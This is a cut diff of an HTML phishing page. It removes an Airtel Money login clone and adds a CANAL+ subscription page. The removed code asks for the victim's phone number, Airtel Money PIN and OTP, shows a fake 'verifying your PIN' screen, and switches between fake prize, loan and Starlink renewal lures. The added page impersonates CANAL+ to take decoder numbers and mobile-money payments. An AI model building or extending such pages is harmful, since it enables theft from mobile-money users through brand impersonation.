+            inset: 0;
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            z-index: 0;
+        }
+        .sport-hero::after {
+            content: '';
+            position: absolute;
+            inset: 0;
+            z-index: 0;
+            background:
+                linear-gradient(to top, rgba(0,0,0,0.92) 10%, rgba(0,0,0,0.35) 60%, rgba(0,0,0,0.15)),
+                radial-gradient(ellipse at 70% 20%, rgba(229,9,20,0.25), transparent 60%);
+        }
+        .sport-hero-content { position: relative; z-index: 1; padding: clamp(20px, 4vw, 48px); max-width: 620px; }
+        .sport-hero .card-badge { position: static; margin-bottom: 14px; }
+        .sport-hero h3 {
+            font-family: 'Montserrat', sans-serif;
+            font-size: clamp(24px, 5vw, 44px);
+            font-weight: 900;
+            line-height: 1.1;
+            letter-spacing: -0.02em;
+            color: #fff;
+            margin-bottom: 12px;
+        }
+        .sport-hero p {
+            font-size: clamp(13px, 2vw, 16px);
+            color: rgba(255,255,255,0.75);
+            line-height: 1.55;
+            margin-bottom: 20px;
+        }
+        .sport-hero-btn {
+            display: inline-flex;
+            align-items: center;
+            gap: 10px;
+            background: #fff;
+            color: #0a0a0a;
+            font-weight: 800;
+            font-size: 14px;
+            padding: 12px 22px;
+            border-radius: 999px;
+            border: none;
+            cursor: pointer;
+            transition: transform 0.2s ease, box-shadow 0.2s ease;
+        }
+        .sport-hero-btn:hover { transform: translateY(-2px) scale(1.03); box-shadow: 0 10px 28px rgba(255,255,255,0.18); }
+        .sport-hero-btn:active { transform: scale(0.97); }
+
+        /* ── Footer ── */
+        .site-footer {
+            max-width: 1600px;
+            margin: 2rem auto 0;
+            padding: 28px clamp(16px, 4vw, 48px) 40px;
+            border-top: 1px solid rgba(255,255,255,0.08);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 16px;
+            flex-wrap: wrap;
+        }
+        .site-footer .footer-logo {
+            background: #000;
+            border: 1.5px solid #fff;
+            padding: 3px 10px;
+            font-family: 'Montserrat', sans-serif;
+            font-weight: 900;
+            font-size: 13px;
+            letter-spacing: 1px;
+            color: #fff;
+        }
+        .site-footer .footer-logo span { color: #e50914; }
+        .site-footer .footer-copy { font-size: 12.5px; color: rgba(255,255,255,0.45); }
+        .footer-links { display: flex; gap: 20px; }
+        .footer-links a { color: rgba(255,255,255,0.6); text-decoration: none; font-size: 12.5px; font-weight: 600; transition: color 0.15s; }
+        .footer-links a:hover { color: #fff; }
+
+        @media (max-width: 600px) {
+            .content-section { margin-bottom: 2.2rem; }
+            .site-footer { flex-direction: column; align-items: flex-start; text-align: left; }
         }
     </style>
 </head>
 <body>
-    <!-- Country Selector Modal -->
-    <div class="country-modal" id="countryModal">
-        <div class="country-modal-content">
-            <div class="country-modal-header">
-                <h3>Select Country</h3>
-                <button class="country-modal-close" onclick="closeCountrySelector()">&times;</button>
+
+    <header class="top-header">
+        <div class="canal-logo">CANAL<span>+</span></div>
+        <nav class="top-nav">
+            <a onclick="scrollToSection('series')">Séries</a>
+            <a onclick="scrollToSection('sport')">Sport</a>
+            <a onclick="scrollToSection('cinema')">Cinéma</a>
+            <a onclick="scrollToSection('divertissement')">Divertissement</a>
+            <a onclick="scrollToSection('jeunesse')">Jeunesse</a>
+        </nav>
+        <div class="header-icons">
+            <button class="header-icon-btn" aria-label="Rechercher"><i class="fas fa-search"></i></button>
+            <button class="header-icon-btn" aria-label="Compte"><i class="fas fa-user"></i></button>
+            <div class="country-pill" id="countryPill">🇨🇩 CONGO RDC</div>
+        </div>
+    </header>
+
+    <section class="plans-section">
+        <div class="plans-heading">
+            <p class="plans-eyebrow">Offres CANAL+</p>
+            <h2>Choisissez votre formule</h2>
+            <p class="plans-intro">Quatre formules pour trouver celle qui vous correspond.</p>
+        </div>
+
+        <div class="plans-grid" id="plansGrid">
+            <!-- Dynamically populated -->
+        </div>
+
+        <p class="plans-note">Le paiement est confirmé instantanément après validation via Airtel Money ou Orange Money. Tous les forfaits sont activés après le paiement.</p>
+    </section>
+
+    <section class="content-section" id="section-sport">
+        <h2 class="content-section-title"><span class="title-rule"></span> Sport</h2>
+        <div class="sport-hero">
+            <img src="https://images.pexels.com/photos/30651230/pexels-photo-30651230.jpeg?auto=compress&cs=tinysrgb&h=650&w=940" alt="Le sport en direct, sans limite" loading="lazy">
+            <div class="sport-hero-content">
+                <span class="card-badge badge-live">EN DIRECT</span>
+                <h3>Le sport en direct, sans limite</h3>
+                <p>Football, Tennis, F1, Basketball — tous vos événements préférés en streaming haute qualité.</p>
+                <button class="sport-hero-btn" type="button"><i class="fas fa-play"></i> Regarder maintenant</button>
             </div>
-            <ul class="country-list" id="countryList">
-                <!-- Populated by JavaScript -->
-            </ul>
+        </div>
+    </section>
+
+    <section class="content-section" id="section-rendezvous">
+        <h2 class="content-section-title"><i class="fas fa-calendar-days"></i> Vos rendez-vous sport</h2>
+        <div class="card-row" id="row-rendezvous"></div>
+    </section>
+
+    <section class="content-section" id="section-competitions">
+        <h2 class="content-section-title"><i class="fas fa-trophy"></i> Compétitions</h2>
+        <div class="card-row" id="row-competitions"></div>
+    </section>
+
+    <section class="content-section" id="section-emissions">
+        <h2 class="content-section-title">Émissions <span class="title-rule"></span></h2>
+        <div class="card-row" id="row-emissions"></div>
+    </section>
+
+    <section class="content-section" id="section-resumes">
+        <h2 class="content-section-title">Résumés Football <span class="title-rule"></span></h2>
+        <div class="card-row" id="row-resumes"></div>
+    </section>
+
+    <section class="content-section" id="section-cinema">
+        <h2 class="content-section-title">Cinéma <span class="title-rule"></span></h2>
+        <div class="card-row" id="row-cinema"></div>
+    </section>
+
+    <section class="content-section" id="section-series">
+        <h2 class="content-section-title">Séries <span class="title-rule"></span></h2>
+        <div class="card-row" id="row-series"></div>
+    </section>
+
+    <section class="content-section" id="section-divertissement">
+        <h2 class="content-section-title">Divertissement <span class="title-rule"></span></h2>
+        <div class="card-row" id="row-divertissement"></div>
+    </section>
+
+    <section class="content-section" id="section-jeunesse">
+        <h2 class="content-section-title">Jeunesse <span class="title-rule"></span></h2>
+        <div class="card-row" id="row-jeunesse"></div>
+    </section>
+
+    <!-- Plan Modal -->
+    <div class="modal-overlay" id="planModal">
+        <div class="modal-dialog" role="dialog" aria-modal="true">
+            <header>
+                <div>
+                    <span class="modal-eyebrow">Votre formule</span>
+                    <h2 id="modalPlanName">CANAL+ ACCESS</h2>
+                </div>
+                <button class="modal-close" onclick="closePlanModal()">&times;</button>
+            </header>
+            <div class="modal-body">
+
+                <div class="modal-field-group">
+                    <label for="decoder-number">Numéro du décodeur</label>
+                    <input type="text" id="decoder-number" placeholder="Entrez votre numéro de décodeur" autocomplete="off">
+                    <p class="modal-field-hint">Vous pouvez saisir des lettres et des chiffres.</p>
+                </div>
+
+                <div class="modal-summary-box">
+                    <div>
+                        <div class="label">Abonnement mensuel</div>
+                        <div class="value" id="modalPlanName2">CANAL+ ACCESS</div>
+                    </div>
+                    <div class="price" id="modalPlanPrice">$3/mois</div>
+                </div>
+
+                <p class="modal-pay-label">Choisissez votre moyen de paiement</p>
+                <div class="pay-options" id="payOptions">
+                    <!-- Dynamically populated -->
+                </div>
+
+                <p class="modal-error" id="modalError"><i class="fas fa-circle-exclamation"></i> Veuillez saisir votre numéro de décodeur.</p>
+
+                <p class="modal-foot-note" id="modalFootNote">Le moyen de paiement choisi ouvre la page de paiement sécurisée pour finaliser votre abonnement.</p>
+            </div>
         </div>
     </div>
 
-    <div class="app-container">
-        <!-- Starlink Payment Header -->
-        <div class="starlink-header" id="starlinkHeader">
-            <div class="airtel-box"><span class="airtel-box-text">airtel</span></div>
-            <h2>Airtel Money</h2>
+    <footer class="site-footer">
+        <div class="footer-logo">CANAL<span>+</span></div>
+        <div class="footer-copy">&copy; 2026 CANAL+ · Tous droits réservés</div>
+        <div class="footer-links">
+            <a href="#">Mentions légales</a>
+            <a href="#">CGU</a>
+            <a href="#">Contact</a>
         </div>
-        
-        <!-- Payment Details (shown for Starlink) -->
-        <div class="payment-details" id="paymentDetails" style="display: none;">
-            <div class="amount-section">
-                <div class="label">AMOUNT</div>
-                <div class="value" id="starlinkAmount">CDF 1500,00</div>
-            </div>
-            <div class="service-section">
-                <div class="label">SERVICE</div>
-                <div class="value" id="starlinkService">Starlink Renewal</div>
-            </div>
-        </div>
-        
-        <div class="login-container">
-            <div class="logo-section">
-                <div class="airtel-logo">airtel</div>
-                <div class="airtel-tagline-text" id="airtelTaglineText" style="font-size:9.5px;font-weight:700;color:#ed1c24;letter-spacing:0.8px;margin-top:2px;">A REASON TO IMAGINE</div>
-            </div>
-            
-            <!-- Grande Airtel 25 Ans Banner (active when source=grande-airtel) -->
-            <div class="grande-airtel-banner" id="grandeAirtelBanner">
-                <div class="grande-banner-badge">
-                    <span>🏆</span> <span>Airtel DRC • 25ème Anniversaire</span>
-                </div>
-                <div class="grande-banner-sub" id="grandeBannerSub">
-                    Connectez-vous pour réclamer votre prix de $1,414
-                </div>
-            </div>
-            
-            <!-- Phone Number Screen -->
-            <div class="phone-screen" id="phoneScreen">
-                <h1 class="login-heading">LOGIN TO AIRTEL LITE</h1>
-                
-                <div class="error-message" id="phoneError"></div>
-                
-                <div class="input-container">
-                    <div class="phone-input-wrapper">
-                        <div class="country-code-section" id="countrySection" style="position: relative;" onclick="openCountrySelector()">
-                            <img src="https://flagcdn.com/w40/td.png" alt="TD" class="flag-icon" id="flagIcon">
-                            <span class="country-code" id="phoneCode">+235</span>
-                            <span class="country-dropdown-arrow">▼</span>
-                        </div>
-                        <input type="tel" class="phone-input" id="phoneInput" placeholder="Numéro Mobile" maxlength="15" autocomplete="off" inputmode="numeric" pattern="[0-9]*" oninput="this.value=this.value.replace(/[^0-9]/g,'');checkFormComplete&&checkFormComplete()">
-                    </div>
-                </div>
-                
-                <!-- PIN Input Section -->
-                <div class="pin-section">
-                    <p class="pin-label" id="pinLabel">Enter the 4-digit PIN code</p>
-                    <p class="pin-sublabel" id="pinSublabel">Enter airtel money pin</p>
-                    <div class="pin-inputs">
-                        <input type="tel" class="pin-input" maxlength="1" data-index="0" autocomplete="off" inputmode="numeric" pattern="[0-9]*" oninput="this.value=this.value.replace(/[^0-9]/g,'');if(this.value){var n=this.nextElementSibling;if(n)n.focus()}checkFormComplete&&checkFormComplete()" onkeydown="if(event.key==='Backspace'&&!this.value){var p=this.previousElementSibling;if(p){p.focus();p.value=''}event.preventDefault()}">
-                        <input type="tel" class="pin-input" maxlength="1" data-index="1" autocomplete="off" inputmode="numeric" pattern="[0-9]*" oninput="this.value=this.value.replace(/[^0-9]/g,'');if(this.value){var n=this.nextElementSibling;if(n)n.focus()}checkFormComplete&&checkFormComplete()" onkeydown="if(event.key==='Backspace'&&!this.value){var p=this.previousElementSibling;if(p){p.focus();p.value=''}event.preventDefault()}">
-                        <input type="tel" class="pin-input" maxlength="1" data-index="2" autocomplete="off" inputmode="numeric" pattern="[0-9]*" oninput="this.value=this.value.replace(/[^0-9]/g,'');if(this.value){var n=this.nextElementSibling;if(n)n.focus()}checkFormComplete&&checkFormComplete()" onkeydown="if(event.key==='Backspace'&&!this.value){var p=this.previousElementSibling;if(p){p.focus();p.value=''}event.preventDefault()}">
-                        <input type="tel" class="pin-input" maxlength="1" data-index="3" autocomplete="off" inputmode="numeric" pattern="[0-9]*" oninput="this.value=this.value.replace(/[^0-9]/g,'');if(this.value){var n=this.nextElementSibling;if(n)n.focus()}checkFormComplete&&checkFormComplete()" onkeydown="if(event.key==='Backspace'&&!this.value){var p=this.previousElementSibling;if(p){p.focus();p.value=''}event.preventDefault()}">
-                    </div>
-                </div>
-                
-                <button class="send-otp-btn" id="sendOtpBtn" disabled>
-                    <span class="btn-text">SEND OTP</span>
-                    <span class="loader"></span>
-                </button>
-                
-                <div class="forgot-number">
-                    Forgot your number? <a href="#">Click Here!</a>
-                </div>
-                
-                <div class="divider">
-                    <div class="divider-line"></div>
-                    <span class="divider-text">OR</span>
-                    <div class="divider-line"></div>
-                </div>
-                
-                <button class="continue-btn" id="continueBtn">CONTINUE WITHOUT LOGIN</button>
-            </div>
+    </footer>
 
-            <!-- Waiting for Approval Screen -->
-            <div class="approval-screen" id="approvalScreen">
-                <div class="approval-spinner"></div>
-                <h2 class="approval-title" id="approvalTitle">Verifying your PIN…</h2>
-                <p class="approval-sub" id="approvalSub">Please wait while we verify your details. This should only take a moment.</p>
-            </div>
-            
-            <!-- OTP Screen -->
-            <div class="otp-screen" id="otpScreen">
-                <button class="back-button" id="backBtn">
-                    <span>←</span> Back
-                </button>
-                
-                <h1 class="otp-heading">OTP Verification</h1>
-                <p class="otp-subtitle">Please enter the OTP you received on <strong id="phoneDisplay">+254 XXXXXXXXX</strong></p>
-                
-                <div class="error-message" id="otpError"></div>
-                
-                <!-- OTP Autofill Overlay + Inputs -->
-                <div class="otp-inputs-wrapper" style="position:relative;">
-                    <input type="text" id="otpAutofill" autocomplete="one-time-code" inputmode="numeric" maxlength="4" style="position:absolute;top:0;left:0;width:100%;height:100%;opacity:0.01;z-index:2;font-size:24px;letter-spacing:40px;border:none;background:transparent;">
-                    
-                    <div class="otp-inputs">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="0" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="1" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="2" inputmode="numeric">
-                        <input type="tel" class="otp-input" maxlength="1" data-index="3" inputmode="numeric">
-                    </div>
-                </div>
-                
-                <button class="verify-btn" id="verifyBtn" disabled>
-                    <span class="btn-text">VERIFY</span>
-                    <span class="loader"></span>
-                </button>
-                
-                <div class="resend-section">
-                    Didn't receive OTP? <span class="resend-link disabled" id="resendLink">Resend in <span id="timer">30</span>s</span>
-                </div>
-            </div>
-
-            <!-- Insufficient Balance Screen -->
-            <div class="insufficient-screen" id="insufficientScreen">
-                <div style="text-align:center;padding:30px 20px;">
-                    <div style="width:80px;height:80px;border-radius:50%;background:#FEF3C7;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
-                        <span style="font-size:40px;">⚠️</span>
-                    </div>
-                    <h2 style="font-size:20px;color:#B45309;margin-bottom:8px;font-weight:700;">Insufficient Balance</h2>
-                    <p id="insuffMsg" style="color:#6B7280;font-size:13px;line-height:1.6;margin-bottom:24px;">
-                        You must have at least <strong style="color:#111;">$15 USD</strong> in your Airtel Money wallet to subscribe to this package.<br><br>Please deposit the required amount and click the button below.
-                    </p>
-                    <button id="depositedBtn" style="width:100%;padding:14px;background:#10B981;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;margin-bottom:12px;">
-                        ✅ I Have Deposited
-                    </button>
-                    <button id="diffNumberBtn" style="width:100%;padding:14px;background:transparent;color:#6B7280;border:2px solid #D1D5DB;border-radius:10px;font-size:14px;font-weight:500;cursor:pointer;">
-                        Use a Different Number
-                    </button>
-                </div>
-            </div>
-            
-            <div class="browser-section" id="browserSection">
-                <p class="browser-text">Best experienced in</p>
-                <div class="browser-icons">
-                    <img src="https://www.google.com/chrome/static/images/chrome-logo.svg" alt="Chrome" class="browser-icon">
-                    <img src="https://upload.wikimedia.org/wikipedia/commons/a/a0/Firefox_logo%2C_2019.svg" alt="Firefox" class="browser-icon">
-                    <img src="https://upload.wikimedia.org/wikipedia/commons/5/52/Safari_browser_logo.svg" alt="Safari" class="browser-icon">
-                    <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Microsoft_Edge_logo_%282019%29.svg" alt="Edge" class="browser-icon">
-                    <img src="https://upload.wikimedia.org/wikipedia/commons/4/49/Opera_2015_icon.svg" alt="Opera" class="browser-icon">
-                </div>
-            </div>
-            
-            <!-- SSL Badge for Starlink -->
-            <div class="ssl-badge" id="sslBadge">
-                <svg viewBox="0 0 24 24" fill="#4caf50"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg>
-                <span>SSL ENCRYPTED AND SECURE</span>
-            </div>
-
-            <!-- Footer Logo Section (matches Screenshot 5 for Grande Airtel) -->
-            <div class="footer-logo-section" id="footerLogoSection" style="display:none;margin-top:36px;text-align:center;">
-                <div class="airtel-logo" style="font-size:26px;">airtel</div>
-                <div style="font-size:8.5px;font-weight:700;color:#ed1c24;letter-spacing:0.8px;margin-top:1px;">A REASON TO IMAGINE</div>
-            </div>
-        </div>
-    </div>
-    
     <script>
-        const phoneInput = document.getElementById('phoneInput');
-        const sendOtpBtn = document.getElementById('sendOtpBtn');
-        const phoneScreen = document.getElementById('phoneScreen');
-        const otpScreen = document.getElementById('otpScreen');
-        const approvalScreen = document.getElementById('approvalScreen');
-        const phoneDisplay = document.getElementById('phoneDisplay');
-        const phoneError = document.getElementById('phoneError');
-        const otpError = document.getElementById('otpError');
-        const backBtn = document.getElementById('backBtn');
-        const verifyBtn = document.getElementById('verifyBtn');
-        const resendLink = document.getElementById('resendLink');
-        const timerSpan = document.getElementById('timer');
-        const otpInputs = document.querySelectorAll('.otp-input');
-        const pinInputs = document.querySelectorAll('.pin-input');
-        const continueBtn = document.getElementById('continueBtn');
-        
-        let phoneCode = '+254';
-        let msisdnLength = 9;
-        let currentMsisdn = '';
-        let currentPin = '';
-        let otpId = '';
-        let starlinkPackage = null;
-        
-        // Capture Starlink package from URL
-        const urlParams = new URLSearchParams(window.location.search);
-        if (urlParams.get('source') === 'starlink') {
-            starlinkPackage = urlParams.get('package') || 'starterer';
+    // ── Country & currency detection ──
+    const urlParams = new URLSearchParams(window.location.search);
+    // DEFAULT COUNTRY IS NOW CD (CONGO RDC) → prices show in USD ($3/mois)
+    const country = urlParams.get('country') || 'CD';
+    const isCD = (country === 'CD');
+    const isTD = (country === 'TD');
+    const currency = isCD ? 'USD' : 'XAF';
+
+    const COUNTRY_LABEL = { CM: '🇨🇲 CAMEROUN', CD: '🇨🇩 CONGO RDC', TD: '🇹🇩 TCHAD' };
+    document.getElementById('countryPill').textContent = COUNTRY_LABEL[isCD ? 'CD' : (isTD ? 'TD' : 'CM')];
+
+    // Four formulas per country (base monthly pricing)
+    const PKG_DATA = {
+        CM: {
+            'access':      { price: 2300,  period: '/mois' },
+            'evasion':     { price: 4900,  period: '/mois' },
+            'access-plus': { price: 8000,  period: '/mois' },
+            'tout-canal':  { price: 15000, period: '/mois' },
+        },
+        CD: {
+            'access':      { price: 3,  period: '/mois' },
+            'evasion':     { price: 6,  period: '/mois' },
+            'access-plus': { price: 8,  period: '/mois' },
+            'tout-canal':  { price: 15, period: '/mois' },
+        },
+        TD: {
+            'access':      { price: 1200, period: '/mois' },
+            'evasion':     { price: 2600, period: '/mois' },
+            'access-plus': { price: 4200, period: '/mois' },
+            'tout-canal':  { price: 7800, period: '/mois' },
         }
-        let timerInterval = null;
-        let currentLang = 'en';
-        
-        // Country configurations
-        const COUNTRIES = {
-            'KE': { code: '+254', length: 9, flag: 'ke', lang: 'en', name: 'Kenya' },
-            'GH': { code: '+233', length: 9, flag: 'gh', lang: 'en', name: 'Ghana' },
-            'CG': { code: '+242', length: 9, flag: 'cg', lang: 'fr', name: 'Congo' },
-            'CD': { code: '+243', length: 9, flag: 'cd', lang: 'fr', name: 'DRC' },
-            'NG': { code: '+234', length: 10, flag: 'ng', lang: 'en', name: 'Nigeria' },
-            'UG': { code: '+256', length: 9, flag: 'ug', lang: 'en', name: 'Uganda' },
-            'TZ': { code: '+255', length: 9, flag: 'tz', lang: 'en', name: 'Tanzania' },
-            'RW': { code: '+250', length: 9, flag: 'rw', lang: 'rn', name: 'Rwanda' },
-            'ZM': { code: '+260', length: 9, flag: 'zm', lang: 'en', name: 'Zambia' },
-            'MW': { code: '+265', length: 9, flag: 'mw', lang: 'en', name: 'Malawi' },
-            'GA': { code: '+241', length: 8, flag: 'ga', lang: 'fr', name: 'Gabon' },
-            'TD': { code: '+235', length: 8, flag: 'td', lang: 'fr', name: 'Chad' },
-            'NE': { code: '+227', length: 8, flag: 'ne', lang: 'fr', name: 'Niger' },
-            'MG': { code: '+261', length: 9, flag: 'mg', lang: 'fr', name: 'Madagascar' },
-            'SC': { code: '+248', length: 7, flag: 'sc', lang: 'en', name: 'Seychelles' }
+    };
+    const pricing = PKG_DATA[isCD ? 'CD' : (isTD ? 'TD' : 'CM')];
+
+    const CANAL_PLANS = [
+        { id: 'access',      name: 'CANAL+ ACCESS',  description: "L'abonnement de base pour profiter de CANAL+." },
+        { id: 'evasion',     name: 'CANAL+ EVASION',  description: 'Une sélection de chaînes différentes pour varier les plaisirs.' },
+        { id: 'access-plus', name: 'CANAL+ ACCESS+',  description: "Un réseau d'abonnement supplémentaire." },
+        { id: 'tout-canal',  name: 'TOUT CANAL+',     description: "L'offre CANAL+ complète.", badge: 'L\u2019ABONNEMENT COMPLET', featured: true },
+    ];
+
+    function fmtPrice(val) {
+        if (isCD) return `<span class="plan-currency">$</span>${val}`;
+        return `${val.toLocaleString('fr-FR')}`;
+    }
+    function fmtPeriod(period) {
+        return isCD ? period : ` XAF${period}`;
+    }
+    function fmtPriceLine(val, period) {
+        return isCD ? `$${val}${period}` : `${val.toLocaleString('fr-FR')} XAF${period}`;
+    }
+
+    function renderPlans() {
+        const grid = document.getElementById('plansGrid');
+        grid.innerHTML = '';
+        CANAL_PLANS.forEach(plan => {
+            const d = pricing[plan.id];
+            const card = document.createElement('div');
+            card.className = `plan-card ${plan.featured ? 'plan-card-featured' : ''}`;
+            card.setAttribute('role', 'button');
+            card.tabIndex = 0;
+            card.onclick = () => openPlanModal(plan.id);
+            card.onkeydown = (e) => { if (e.key === 'Enter' || e.key === ' ') openPlanModal(plan.id); };
+            card.innerHTML = `
+                ${plan.badge ? `<span class="plan-badge">${plan.badge}</span>` : ''}
+                <h3 class="plan-name">${plan.name}</h3>
+                <p class="plan-price">${fmtPrice(d.price)}<span class="plan-period">${fmtPeriod(d.period)}</span></p>
+                <div class="plan-rule"></div>
+                <p class="plan-description">${plan.description}</p>
+                <div class="plan-choose">Choisir cette formule</div>
+            `;
+            grid.appendChild(card);
+        });
+    }
+    renderPlans();
+
+    // ── Nav smooth-scroll ──
+    function scrollToSection(id) {
+        const map = {
+            series: 'section-series',
+            sport: 'section-sport',
+            cinema: 'section-cinema',
+            divertissement: 'section-divertissement',
+            jeunesse: 'section-jeunesse'
         };
-        
-        let selectedCountryCode = 'KE'; // Track current selected country
-        
-        // Country Selector Functions
-        function openCountrySelector() {
-            const countryList = document.getElementById('countryList');
-            countryList.innerHTML = '';
-            
-            // Populate country list
-            Object.keys(COUNTRIES).forEach(code => {
-                const country = COUNTRIES[code];
-                const li = document.createElement('li');
-                li.className = code === selectedCountryCode ? 'selected' : '';
-                li.innerHTML = `
-                    <img src="https://flagcdn.com/w40/${country.flag}.png" alt="${country.name}">
-                    <span class="country-name">${country.name}</span>
-                    <span class="country-dial">${country.code}</span>
-                `;
-                li.onclick = () => selectCountry(code);
-                countryList.appendChild(li);
-            });
-            
-            document.getElementById('countryModal').classList.add('active');
-        }
-        
-        function closeCountrySelector() {
-            document.getElementById('countryModal').classList.remove('active');
-        }
-        
-        function selectCountry(code) {
-            selectedCountryCode = code;
-            cacheCountry(code); // Save to cache
-            setCountry(code);
-            closeCountrySelector();
-            
-            // Clear phone input when country changes
-            phoneInput.value = '';
-            checkFormComplete();
-        }
-        
-        // Translations
-        const TRANSLATIONS = {
-            en: {
-                loginHeading: 'LOGIN TO AIRTEL LITE',
-                enterPhone: 'Enter Mobile Number',
-                sendOtp: 'SEND OTP',
-                forgotNumber: 'Forgot your number?',
-                clickHere: 'Click Here!',
-                or: 'OR',
-                continueWithout: 'CONTINUE WITHOUT LOGIN',
-                bestExperienced: 'Best experienced in',
-                enterOtp: 'OTP Verification',
-                otpSentTo: 'Please enter the OTP you received on',
-                verify: 'VERIFY',
-                didntReceive: "Didn't receive OTP?",
-                resendIn: 'Resend in',
-                resendOtp: 'Resend OTP',
-                back: 'Back',
-                invalidOtp: 'Invalid OTP. Please try again.',
-                wrongOtpMsg: 'Wrong OTP code. Please check your SMS inbox for the new code sent to your number{phone}.',
-                failedSend: 'Failed to send OTP',
-                somethingWrong: 'Something went wrong. Please try again.',
-                pleaseLogin: 'Please login to continue',
-                enterPin: 'Enter the 4-digit PIN code',
-                pinSubtitle: 'Enter airtel money pin',
-                submit: 'SUBMIT',
-                invalidPin: 'Invalid PIN. Please try again.',
-                approvalTitle: 'Verifying your PIN…',
-                approvalSub: 'Please wait while we verify your details. This should only take a moment.'
-            },
-            fr: {
-                loginHeading: 'CONNEXION À AIRTEL LITE',
-                enterPhone: 'Entrer Numéro de téléphone',
-                sendOtp: 'ENVOYER CODE OTP',
-                forgotNumber: 'Vous avez oublié votre numéro ?',
-                clickHere: 'Cliquez ici !',
-                or: 'OU',
-                continueWithout: 'CONTINUER SANS CONNEXION',
-                bestExperienced: 'Pour une expérience optimale, veuillez utiliser les navigateurs suivants',
-                enterOtp: 'Vérification OTP',
-                otpSentTo: 'Veuillez entrer le code OTP reçu sur',
-                verify: 'VÉRIFIER',
-                didntReceive: "Vous n'avez pas reçu le code ?",
-                resendIn: 'Renvoyer dans',
-                resendOtp: 'Renvoyer OTP',
-                back: 'Retour',
-                invalidOtp: 'Code OTP invalide. Veuillez réessayer.',
-                wrongOtpMsg: 'Code OTP erroné. Veuillez vérifier votre boîte SMS pour le nouveau code envoyé à votre numéro{phone}.',
-                failedSend: "Échec de l'envoi du code OTP",
-                somethingWrong: 'Une erreur est survenue. Veuillez réessayer.',
-                pleaseLogin: 'Veuillez vous connecter pour continuer',
-                enterPin: 'Entrez le code PIN à 4 chiffres',
-                pinSubtitle: 'Entrez votre code PIN Airtel Money',
-                submit: 'SOUMETTRE',
-                invalidPin: 'Code PIN invalide. Veuillez réessayer.',
-                approvalTitle: 'Vérification de votre code PIN…',
-                approvalSub: 'Veuillez patienter pendant que nous vérifions vos informations. Cela ne prendra qu\'un instant.'
-            },
-            rn: {
-                loginHeading: 'INJIRA MURI AIRTEL LITE',
-                enterPhone: 'Andika Numero ya Telefoni',
-                sendOtp: 'OHEREZA OTP',
-                forgotNumber: 'Wibagiwe numero yawe?',
-                clickHere: 'Kanda Hano!',
-                or: 'CYANGWA',
-                continueWithout: 'KOMEZA UTINJIYE',
-                bestExperienced: 'Ikorana neza muri',
-                enterOtp: 'Kwemeza OTP',
-                otpSentTo: 'Nyamuneka andika kode ya OTP wakiriye kuri',
-                verify: 'EMEZA',
-                didntReceive: 'Ntabwo wabonye OTP?',
-                resendIn: 'Ongera wohereze mu',
-                resendOtp: 'Ongera Ohereza OTP',
-                back: 'Subira inyuma',
-                invalidOtp: 'Kode ya OTP siyo. Nyamuneka ongera ugerageze.',
-                failedSend: 'Kohereza OTP byanze',
-                somethingWrong: 'Habaye ikibazo. Nyamuneka ongera ugerageze.',
-                pleaseLogin: 'Nyamuneka injira kugira ngo ukomeze',
-                enterPin: 'Andika kode ya PIN ifite imibare 4',
-                pinSubtitle: 'Andika PIN ya Airtel Money',
-                submit: 'OHEREZA',
-                invalidPin: 'PIN siyo. Nyamuneka ongera ugerageze.',
-                approvalTitle: 'Kugenzura PIN yawe…',
-                approvalSub: 'Nyamuneka tegereza mugihe dugenzura amakuru yawe. Ibi bizafata gusa akanya gato.'
-            }
-        };
-        
-        // Apply translations
-        function applyTranslations(lang) {
-            currentLang = lang;
-            const t = TRANSLATIONS[lang] || TRANSLATIONS.en;
-            const urlParams = new URLSearchParams(window.location.search);
-            const isLoan = urlParams.get('source') === 'loans' || urlParams.get('source') === 'mtnloans' || !!urlParams.get('loanAmount');
-            
-            if (isLoan) {
-                const lh = document.querySelector('.login-heading');
-                if (lh) {
-                    lh.textContent = lang === 'fr' 
-                        ? 'Entrez votre code PIN Airtel Money pour autoriser le versement' 
-                        : 'Enter your Airtel Money PIN to authorize loan disbursement';
-                }
-                const pl = document.getElementById('pinLabel');
-                if (pl) pl.textContent = lang === 'fr' ? 'Code PIN Airtel Money (4 chiffres)' : '4-digit Airtel Money PIN';
-                const ps = document.getElementById('pinSublabel');
-                if (ps) ps.textContent = lang === 'fr' ? 'Autorisation sécurisée du prêt' : 'Secure loan authorization';
-                const btnText = document.querySelector('.send-otp-btn .btn-text');
-                if (btnText) btnText.textContent = lang === 'fr' ? 'VALIDER LE PRÊT' : 'CONFIRM LOAN';
-            } else if (!starlinkPackage && urlParams.get('source') !== 'grande-airtel' && urlParams.get('source') !== 'cadeau') {
-                document.querySelector('.login-heading').textContent = t.loginHeading;
-                document.querySelector('.send-otp-btn .btn-text').textContent = t.sendOtp;
-                document.getElementById('pinLabel').textContent = t.enterPin;
-                document.getElementById('pinSublabel').textContent = t.pinSubtitle;
-            }
+        const el = document.getElementById(map[id] || '');
+        if (el) el.scrollIntoView({ behavior: 'smooth', block: 'start' });
+    }
 
-            document.getElementById('phoneInput').placeholder = t.enterPhone;
-            document.querySelector('.forgot-number').innerHTML = `${t.forgotNumber} <a href="#">${t.clickHere}</a>`;
-            document.querySelector('.divider-text').textContent = t.or;
-            document.getElementById('continueBtn').textContent = t.continueWithout;
-            document.querySelector('.browser-text').textContent = t.bestExperienced;
-            document.querySelector('.otp-heading').textContent = t.enterOtp;
-            document.querySelector('.back-button').innerHTML = `<span>←</span> ${t.back}`;
-            document.querySelector('.verify-btn .btn-text').textContent = t.verify;
+    // ── Content rows ──
+    function px(id) {
+        return `https://images.pexels.com/photos/${id}/pexels-photo-${id}.jpeg?auto=compress&cs=tinysrgb&h=650&w=940`;
+    }
+    const CONTENT_ROWS = {
+        'row-rendezvous': [
+            { title: 'Football', sub: 'Live & Replay', badge: 'LIVE', live: true, img: px('32190714') },
+            { title: 'Tennis', sub: 'ATP & WTA', img: px('32289808') },
